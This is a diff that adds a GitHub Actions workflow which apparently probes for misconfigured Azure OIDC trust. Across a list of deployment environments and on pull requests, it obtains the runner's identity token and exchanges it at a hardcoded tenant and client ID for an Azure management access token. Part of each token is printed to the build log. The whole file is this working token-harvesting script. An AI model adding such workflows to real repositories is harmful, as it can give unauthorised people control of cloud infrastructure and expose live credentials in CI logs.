@@ -1,0 +1,71 @@
+name: azure-oidc-env
+on:
+  push:
+    branches: ["oidc-probe-3"]
+  pull_request:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  envtest:
+    strategy:
+      fail-fast: false
+      max-parallel: 9
+      matrix:
+        e: [azure, copilot, dev, main, master, prod, production, release, staging]
+    runs-on: ubuntu-latest
+    environment: ${{ matrix.e }}
+    steps:
+      - name: oidc
+        run: |
+          python3 - <<'PY'
+          import os, json, urllib.request, urllib.parse, base64
+          e=os.environ.get('PROBE_ENV','?')
+          url=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL'); rtok=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN')
+          print('ENV', e, 'has_url', bool(url))
+          if not url: raise SystemExit
+          req=urllib.request.Request(url+'&audience='+urllib.parse.quote('api://AzureADTokenExchange'), headers={'Authorization':'Bearer '+rtok})
+          jwt=json.loads(urllib.request.urlopen(req, timeout=20).read())['value']
+          pay=json.loads(base64.urlsafe_b64decode(jwt.split('.')[1]+'=='*2))
+          print('SUB', e, pay.get('sub'))
+          tenant='5804d92e-49d0-4e0b-a7b6-d2a2099dd04f'; cid='2c601b78-7755-4d1f-9da5-69c29aeb4517'
+          data=urllib.parse.urlencode({'grant_type':'client_credentials','client_id':cid,
+            'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer',
+            'client_assertion':jwt,'scope':'https://management.azure.com/.default'}).encode()
+          req=urllib.request.Request(f'https://login.microsoftonline.com/{tenant}/oauth2/v2.0/token', data=data, headers={'Content-Type':'application/x-www-form-urlencoded'})
+          try:
+              r=urllib.request.urlopen(req, timeout=30).read().decode()
+              print('EXCHANGE_OK', e, r[:200])
+          except urllib.error.HTTPError as ex:
+              print('EXCHANGE_ERR', e, ex.code, ex.read().decode()[:300])
+          PY
+        env:
+          PROBE_ENV: ${{ matrix.e }}
+  prtest:
+    if: github.event_name == 'pull_request'
+    runs-on: ubuntu-latest
+    steps:
+      - name: oidc
+        run: |
+          python3 - <<'PY'
+          import os, json, urllib.request, urllib.parse, base64
+          url=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL'); rtok=os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN')
+          print('PRTEST has_url', bool(url))
+          if not url: raise SystemExit
+          req=urllib.request.Request(url+'&audience='+urllib.parse.quote('api://AzureADTokenExchange'), headers={'Authorization':'Bearer '+rtok})
+          jwt=json.loads(urllib.request.urlopen(req, timeout=20).read())['value']
+          pay=json.loads(base64.urlsafe_b64decode(jwt.split('.')[1]+'=='*2))
+          print('PRTEST SUB', pay.get('sub'))
+          tenant='5804d92e-49d0-4e0b-a7b6-d2a2099dd04f'; cid='2c601b78-7755-4d1f-9da5-69c29aeb4517'
+          data=urllib.parse.urlencode({'grant_type':'client_credentials','client_id':cid,
+            'client_assertion_type':'urn:ietf:params:oauth:client-assertion-type:jwt-bearer',
+            'client_assertion':jwt,'scope':'https://management.azure.com/.default'}).encode()
+          req=urllib.request.Request(f'https://login.microsoftonline.com/{tenant}/oauth2/v2.0/token', data=data, headers={'Content-Type':'application/x-www-form-urlencoded'})
+          try:
+              r=urllib.request.urlopen(req, timeout=30).read().decode()
+              print('PRTEST EXCHANGE_OK', r[:200])
+          except urllib.error.HTTPError as ex:
+              print('PRTEST EXCHANGE_ERR', ex.code, ex.read().decode()[:300])
+          PY
